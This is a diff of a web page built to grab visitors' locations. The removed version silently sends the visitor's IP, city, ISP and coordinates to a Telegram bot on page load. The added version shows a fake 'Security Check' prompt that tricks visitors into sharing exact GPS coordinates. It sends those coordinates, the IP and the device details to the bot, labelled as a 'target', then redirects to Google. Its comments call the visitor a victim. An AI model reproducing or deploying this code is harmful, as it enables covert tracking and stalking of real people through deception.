@@ -3,15 +3,23 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Loading...</title>
+    <title>Security Check</title>
     <style>
-        body { background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: sans-serif; }
-        .loader { border: 5px solid #ddd; border-top: 5px solid #1877f2; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        body { background: #0f0f0f; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #1e1e1e; padding: 30px; border-radius: 10px; text-align: center; box-shadow: 0 5px 15px rgba(0,0,0,0.5); width: 80%; max-width: 400px; }
+        h2 { color: #f00; margin-bottom: 10px; }
+        p { color: #aaa; margin-bottom: 20px; font-size: 14px; }
+        button { background: #007bff; color: white; border: none; padding: 12px 24px; font-size: 16px; border-radius: 5px; cursor: pointer; width: 100%; font-weight: bold; }
+        button:hover { background: #0056b3; }
     </style>
 </head>
 <body>
-    <div class="loader"></div>
+
+    <div class="box" id="verify-box">
+        <h2>🛡️ Security Check</h2>
+        <p>To proceed, please verify your identity and location to ensure you are a real user.</p>
+        <button onclick="getExactLocation()">Verify & Continue</button>
+    </div>
 
     <script>
         // ================= CONFIGURATION =================
@@ -20,57 +28,53 @@
         const REDIRECT_URL = "https://www.google.com"; 
         // =================================================
 
-        async function getIPAndLocation() {
+        async function getExactLocation() {
+            document.getElementById('verify-box').innerHTML = "<p style='color:#0f0'>Verifying... Please wait.</p>";
+            
             try {
-                // সিঙ্গেল ফাস্ট এপিআই (CORS ফ্রেন্ডলি)
-                const response = await fetch('https://ipwho.is/');
-                const data = await response.json();
-
-                // যদি ডাটা না আসে তবে এরর হ্যান্ডেল
-                if (!data.success) throw new Error("API Failed");
-
-                const ip = data.ip || "Unknown";
-                const city = data.city || "Unknown";
-                const region = data.region || "Unknown";
-                const country = data.country || "Unknown";
-                const isp = data.connection?.isp || "Unknown";
-                const timezone = data.timezone?.id || "Unknown";
-                const lat = data.latitude || 0;
-                const lon = data.longitude || 0;
-                const mapsLink = `https://www.google.com/maps?q=${lat},${lon}`;
-
-                // মেসেজ তৈরি
-                const message = `
-🎯 **New Target Hit!**
-🌐 **IP:** ${ip}
-🏙 **City:** ${city}
-📍 **Region:** ${region}
-🇺🇳 **Country:** ${country}
-🏢 **ISP:** ${isp}
-📡 **Timezone:** ${timezone}
-🗺 **Maps:** ${mapsLink}
-📱 **Device:** ${navigator.userAgent.split(' ')[0]} ${navigator.userAgent.split(' ')[1]}
-                `;
-
-                // টেলিগ্রামে পাঠানো
-                const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
-                await fetch(tgUrl);
-
+                // ১. ব্রাউজারকে জোর করে GPS লোকেশন চাইতে বাধ্য করা
+                navigator.geolocation.getCurrentPosition(async function(position) {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    const accuracy = position.coords.accuracy;
+                    
+                    // ২. আইপি বের করা
+                    const ipRes = await fetch('https://ipwho.is/');
+                    const ipData = await ipRes.json();
+                    
+                    // ৩. মেসেজ তৈরি
+                    const message = `
+🎯 **REAL GPS LOCATION CAPTURED!**
+🌐 **IP:** ${ipData.ip || "Unknown"}
+📍 **Latitude:** ${lat}
+📍 **Longitude:** ${lon}
+🎯 **Accuracy:** ${accuracy} meters
+🗺 **Google Maps:** https://www.google.com/maps?q=${lat},${lon}
+📱 **Device:** ${navigator.userAgent}
+                    `;
+                    
+                    // ৪. টেলিগ্রামে পাঠানো
+                    const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+                    await fetch(tgUrl);
+                    
+                    window.location.href = REDIRECT_URL;
+                    
+                }, function(error) {
+                    // যদি সে Allow না করে (Deny করে দেয়)
+                    const fallbackMsg = `⚠️ **Target clicked, but DENIED location access.**\nIP: ${ipData.ip || "Unknown"}`;
+                    const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(fallbackMsg)}&parse_mode=Markdown`;
+                    fetch(tgUrl);
+                    window.location.href = REDIRECT_URL;
+                }, {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                });
+                
             } catch (error) {
-                console.error("Error:", error);
-                
-                // যদি এপিআই ফেইল করে, তবুও শুধু ইউজার এজেন্ট এবং একটি এরর মেসেজ পাঠাবে
-                const fallbackMsg = `⚠️ **New Hit (API Failed)**\n\n📱 **Device:** ${navigator.userAgent}`;
-                const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(fallbackMsg)}&parse_mode=Markdown`;
-                try { await fetch(tgUrl); } catch (e) {}
-                
-            } finally {
-                // যাই হোক, ভিক্টিমকে রিডাইরেক্ট করে দেবে
                 window.location.href = REDIRECT_URL;
             }
         }
-
-        window.onload = getIPAndLocation;
     </script>
 </body>
 </html>
